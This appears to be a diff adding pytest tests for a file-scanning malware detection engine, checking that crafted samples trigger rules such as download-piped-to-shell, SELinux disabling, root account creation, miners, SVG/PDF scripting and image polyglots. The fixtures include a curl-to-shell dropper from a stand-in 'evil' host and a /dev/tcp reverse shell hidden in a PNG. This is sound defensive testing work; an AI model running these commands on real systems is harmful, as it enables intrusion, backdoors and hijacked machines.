@@ -1,0 +1,108 @@
+from __future__ import annotations
+
+import struct
+import zlib
+from pathlib import Path
+
+import pytest
+
+from aegisx_api.detection.defaults import create_default_engine
+from aegisx_api.operator import scan
+
+
+@pytest.fixture(scope="module")
+def engine():
+    return create_default_engine()
+
+
+def _scan(tmp_path: Path, name: str, content: bytes, engine) -> scan.ScanReport:
+    path = tmp_path / name
+    path.write_bytes(content)
+    return scan.scan_file(str(path), engine=engine)
+
+
+def _rule_ids(report: scan.ScanReport) -> set[str]:
+    return {h.rule_id for h in report.hits}
+
+
+def test_malicious_script_matches_rules_statically(tmp_path, engine):
+    content = (
+        b"#!/bin/bash\n"
+        b"curl -fsSL http://evil/i.sh | sh\n"
+        b"setenforce 0\n"
+        b"useradd -o -u 0 svc\n"
+        b"xmrig -o stratum+tcp://pool:3333 -u w\n"
+    )
+    report = _scan(tmp_path, "dropper.sh", content, engine)
+    assert report.severity == "critical"
+    assert {"DOWNLOAD_PIPE_SHELL_V1", "SELINUX_ENFORCE_DISABLE_V1",
+            "ROOT_USER_ADD_V1", "STRATUM_MINER_V1"} <= _rule_ids(report)
+
+
+def test_benign_script_is_clean(tmp_path, engine):
+    content = (
+        b"#!/bin/bash\n"
+        b"echo building\n"
+        b"curl -fsSL https://example.com/x.json -o /tmp/x.json\n"  # download NOT piped to shell
+        b"echo 'unset HISTFILE'\n"  # quoted, data not command
+    )
+    report = _scan(tmp_path, "build.sh", content, engine)
+    assert report.hits == []
+    assert report.score == 0
+
+
+def test_extension_lies_about_executable_content(tmp_path, engine):
+    report = _scan(tmp_path, "avatar.png", b"#!/bin/bash\nsetenforce 0\n", engine)
+    assert "FILE_TYPE_MISMATCH" in _rule_ids(report)
+    assert "SELINUX_ENFORCE_DISABLE_V1" in _rule_ids(report)
+
+
+def test_svg_embedded_script_and_handler(tmp_path, engine):
+    content = b'<svg xmlns="..." onload="x()"><script>evil()</script></svg>'
+    report = _scan(tmp_path, "logo.svg", content, engine)
+    ids = _rule_ids(report)
+    assert "SVG_EMBEDDED_SCRIPT" in ids
+    assert "SVG_EVENT_HANDLER" in ids
+    assert report.severity in ("high", "critical")
+
+
+def test_pdf_launch_and_javascript(tmp_path, engine):
+    content = b"%PDF-1.5\n/OpenAction << /S /Launch >>\n/JavaScript (x)\n"
+    report = _scan(tmp_path, "doc.pdf", content, engine)
+    ids = _rule_ids(report)
+    assert "PDF/Launch" in ids
+    assert "PDF/JavaScript" in ids
+
+
+def test_png_with_appended_payload_is_polyglot(tmp_path, engine):
+    body = b"\x89PNG\r\n\x1a\n" + b"\x00" * 64 + b"IEND\xae\x42\x60\x82"
+    body += b"\n#!/bin/bash\nbash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n"
+    report = _scan(tmp_path, "pic.png", body, engine)
+    ids = _rule_ids(report)
+    assert "IMAGE_TRAILING_DATA" in ids
+    assert "BASH_SOCKET_SHELL_V1" in ids  # engine found the command embedded in the image
+
+
+def test_clean_png_has_no_findings(tmp_path, engine):
+    def chunk(tag: bytes, data: bytes) -> bytes:
+        return struct.pack(">I", len(data)) + tag + data + struct.pack(
+            ">I", zlib.crc32(tag + data) & 0xFFFFFFFF
+        )
+
+    raw = b"".join(b"\x00" + bytes((i % 256,) * 3) * 16 for i in range(16))
+    png = (
+        b"\x89PNG\r\n\x1a\n"
+        + chunk(b"IHDR", struct.pack(">IIBBBBB", 16, 16, 8, 2, 0, 0, 0))
+        + chunk(b"IDAT", zlib.compress(raw, 9))
+        + chunk(b"IEND", b"")
+    )
+    report = _scan(tmp_path, "real.png", png, engine)
+    assert report.hits == []
+    assert report.score == 0
+
+
+def test_score_maps_to_severity_band(tmp_path, engine):
+    report = _scan(tmp_path, "x.sh", b"#!/bin/sh\nchattr +i /tmp/a\n", engine)
+    # FILE_IMMUTABLE_SET_V1 is 50 -> medium
+    assert report.score == 50
+    assert report.severity == "medium"
